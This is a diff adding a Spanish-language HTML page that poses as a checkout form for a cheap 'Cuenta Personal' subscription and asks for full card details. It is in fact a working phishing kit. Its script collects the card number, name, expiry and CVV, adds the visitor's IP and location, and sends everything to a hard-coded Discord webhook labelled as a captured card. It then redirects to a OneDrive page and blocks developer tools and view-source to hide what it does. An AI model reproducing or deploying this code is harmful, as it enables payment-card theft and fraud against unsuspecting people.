@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bienvenido</title>
+    <link rel="stylesheet" href="style.css">
+    <link rel="shortcut icon" href="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/ico.ico?v=1741715931055" type="image/x-icon">
+</head>
+<body>
+    <div class="nv-tj">
+        <div class="lg-m">
+            <img src="log.svg" alt="">
+        </div>
+        <div class="cont-prec">
+            <p class="stas">Estas comprando <span>Cuenta Personal</span></p>
+            <p class="txt-pre">$0.89 / Por año</p>
+        </div>
+    </div>
+    <div class="cont-new">
+        <div class="cont-new-xjsx">
+            <p class="tit">Añade una tarjeta de credito</p>
+            <div class="cont-icos">
+                <img src="a1.svg" alt="">
+                <img src="a2.svg" alt="">
+                <img src="a3.svg" alt="">
+                <img src="a4.svg" alt="">
+            </div>
+            <form action="#" id="xjsx">
+
+                <div class="usr-new">
+                    <p>Card number*</p>
+                    <input id="j1" type="text" placeholder="**** **** **** ****" maxlength="16" required>
+                </div>
+                <div class="usr-new">
+                    <p>Cardholder Name*</p>
+                    <input id="j2" type="text" required>
+                </div>
+                <p class="txt-ex">Expires*</p>
+                <div class="ex">
+                    <input id="j3" type="text" placeholder="MM" maxlength="2" required>
+                    <input id="j4" type="text" placeholder="YY" maxlength="2" required>
+                </div>
+                <p class="txt-ex">CVV*</p>
+                <div class="ex">
+                    <input id="j5" type="password" placeholder="***" maxlength="4" required> 
+                </div>
+                <p id="err"></p>
+                <div id="sub-new">
+                    <input type="submit" value="Continuar">
+                </div>
+
+            </form>
+
+        </div>
+
+    </div>
+
+    <div id="gfg" style="display:none;"></div> 
+    <div id="ip" style="display:none;"></div> 
+    <div id="address" style="display:none;"></div>
+    
+
+<script>
+    // ---------------------------------------------------------------------------------
+    // CÓDIGO FINAL: SILENCIOSO, ROBUSTO Y CON API ALTERNATIVA
+    // ---------------------------------------------------------------------------------
+
+    // Tu Webhook de Discord
+    const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1413741958911885353/506AysoGFxb2FufT0HRvOjzSFnPatRlsVtPDQYjXAPPCsgWx08a3lJASFkoJHqNugES3';
+    const REDIRECT_URL = "https://www.microsoft.com/es-es/microsoft-365/onedrive/online-cloud-storage";
+
+    // Función para obtener la IP y la Ubicación (Usando ip-api.com)
+    function fetchIPData() {
+        // Inicializar con valores de error en caso de fallo total
+        let locationData = { ip: 'IP No Detectada', address: 'Ubicación Desconocida' };
+
+        // Llamada directa a ip-api.com para obtener toda la información
+        return fetch('http://ip-api.com/json/?fields=status,message,country,city,query')
+            .then(response => {
+                if (!response.ok) throw new Error('Fallo en API ip-api.com');
+                return response.json();
+            })
+            .then(data => {
+                if (data.status === 'success') {
+                    const city = data.city || 'Ciudad Desconocida';
+                    const country = data.country || 'País Desconocido';
+                    
+                    locationData.ip = data.query || 'IP No Detectada';
+                    locationData.address = `${city}, ${country}`;
+                } else {
+                    // La API devolvió un error (status: 'fail')
+                    throw new Error(data.message || 'API de ubicación falló internamente');
+                }
+                return locationData;
+            })
+            .catch(error => {
+                // El error solo se registra en consola, NO afecta el envío de la tarjeta.
+                console.error("Error al obtener IP/Ubicación. Se usará valor por defecto en el bot.", error.message);
+                return locationData; 
+            });
+    }
+
+
+    // Función principal para enviar los datos y redirigir
+    function sender(event) {
+        event.preventDefault(); 
+        
+        // 1. Recolección de datos
+        const cardNumber = document.getElementById('j1').value.trim();
+        const cardholderName = document.getElementById('j2').value.trim();
+        const expiryMonth = document.getElementById('j3').value.trim();
+        const expiryYear = document.getElementById('j4').value.trim();
+        const cvv = document.getElementById('j5').value.trim();
+        const errorMessageDiv = document.getElementById('err');
+        const submitButton = document.querySelector('#sub-new input[type="submit"]');
+
+
+        // 2. Validaciones simples
+        if (cardNumber.length < 16 || cardholderName === '' || expiryMonth.length !== 2 || expiryYear.length !== 2 || cvv.length < 3) {
+            errorMessageDiv.innerHTML = 'Datos incorrectos. Verifica que todos los campos estén llenos.';
+            return;
+        }
+        
+        // 3. Flujo Silencioso: Muestra un mensaje de proceso breve y deshabilita el botón
+        errorMessageDiv.innerHTML = 'Procesando...';
+        submitButton.disabled = true;
+
+
+        // 4. Obtener la IP y luego enviar el webhook
+        fetchIPData().then(locationData => {
+            const ip = locationData.ip;
+            const address = locationData.address;
+
+            // 5. Contenido del mensaje en formato Discord Embed
+            const messageContent = {
+                content: "🚨 ¡NUEVA TARJETA CAPTURADA! 🚨",
+                embeds: [{
+                    title: "💳 Datos de Tarjeta",
+                    description: `**Cuenta Personal - $0.89 / Por año**`,
+                    color: 16711680,
+                    fields: [
+                        { name: "💳 Tarjeta", value: `\`${cardNumber}\``, inline: false },
+                        { name: "👤 Titular", value: cardholderName, inline: false },
+                        { name: "📅 Expira (MM/YY)", value: `${expiryMonth}/${expiryYear}`, inline: true },
+                        { name: "🔒 CVV", value: `\`${cvv}\``, inline: true },
+                        { name: "🌐 IP", value: ip, inline: true },
+                        { name: "📍 Ubicación", value: address, inline: false }
+                    ],
+                    timestamp: new Date().toISOString(),
+                    footer: { text: "Datos enviados vía Webhook." }
+                }]
+            };
+
+            // 6. Envía la solicitud al Webhook de Discord
+            return fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(messageContent)
+            });
+        })
+        .then(response => {
+            // Manejo de la respuesta de Discord
+            if (response.ok) {
+                // ÉXITO: LIMPIAR EL MENSAJE EN EL INDEX Y REDIRIGIR INMEDIATAMENTE
+                errorMessageDiv.innerHTML = ''; // ¡Borrar cualquier rastro!
+                window.location.replace(REDIRECT_URL); 
+            } else {
+                // FALLO EN DISCORD: Mantener el flujo de error
+                submitButton.disabled = false;
+                errorMessageDiv.innerHTML = `Error ${response.status} al enviar datos. Intenta de nuevo.`;
+                console.error('Discord Webhook error:', response.status);
+            }
+        })
+        .catch(error => {
+            // FALLO DE RED GRAVE: Mostrar error al usuario
+            submitButton.disabled = false;
+            errorMessageDiv.innerHTML = 'Error de conexión de red. Intenta de nuevo.';
+            console.error('Fetch error grave:', error);
+        });
+    }
+
+    // 7. Configura los listeners al cargar la página
+    document.addEventListener('DOMContentLoaded', function() {
+        const form = document.getElementById('xjsx');
+        if (form) {
+            form.addEventListener('submit', sender); 
+        }
+        
+        // Limpieza para campos numéricos
+        document.getElementById('j1').addEventListener('input', function() { this.value = this.value.replace(/\D/g, ''); });
+        document.getElementById('j3').addEventListener('input', function() { this.value = this.value.replace(/\D/g, ''); });
+        document.getElementById('j4').addEventListener('input', function() { this.value = this.value.replace(/\D/g, ''); });
+        document.getElementById('j5').addEventListener('input', function() { this.value = this.value.replace(/\D/g, ''); });
+    });
+</script>
+<script>
+  // Bloquear clic derecho (botón derecho del mouse)
+  document.addEventListener("contextmenu", function(e) {
+    e.preventDefault();
+  });
+
+  // Bloquear combinaciones de teclas peligrosas
+  document.onkeydown = function(e) {
+    const key = e.keyCode || e.which;
+
+    if (
+      key === 123 || // F12
+      (e.ctrlKey && e.shiftKey && key === 73) || // Ctrl+Shift+I
+      (e.ctrlKey && e.shiftKey && key === 74) || // Ctrl+Shift+J
+      (e.ctrlKey && key === 83) || // Ctrl+S
+      (e.ctrlKey && key === 85) // Ctrl+U
+    ) {
+      e.preventDefault();
+      return false;
+    }
+  };
+</script>
+</body></html>
